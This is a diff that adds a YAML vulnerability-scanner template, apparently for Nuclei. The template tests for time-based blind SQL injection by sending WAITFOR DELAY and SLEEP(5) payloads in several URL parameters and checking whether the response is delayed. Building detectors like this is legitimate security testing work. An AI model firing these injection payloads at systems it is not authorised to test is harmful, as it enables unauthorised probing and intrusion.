@@ -1,0 +1,23 @@
+id: sqli-time-based
+
+info:
+  name: Time-Based Blind SQL Injection
+  author: antigravity
+  severity: critical
+  description: Detects time-based blind SQL injection vulnerabilities by injecting sleep commands and measuring response time.
+  tags: sqli, blind, time-based, vulnerability
+
+requests:
+  - method: GET
+    path:
+      - "{{BaseURL}}?id=1' WAITFOR DELAY '0:0:5'--"
+      - "{{BaseURL}}?id=1' AND (SELECT * FROM (SELECT(SLEEP(5)))bAKL) AND 'vRxe'='vRxe"
+      - "{{BaseURL}}?id=1 AND (SELECT * FROM (SELECT(SLEEP(5)))bAKL) AND 'vRxe'='vRxe"
+      - "{{BaseURL}}?q=1' AND SLEEP(5)#"
+      - "{{BaseURL}}?search=1' AND SLEEP(5)#"
+      - "{{BaseURL}}?query=1' AND SLEEP(5)#"
+
+    matchers:
+      - type: dsl
+        dsl:
+          - "duration>=5"
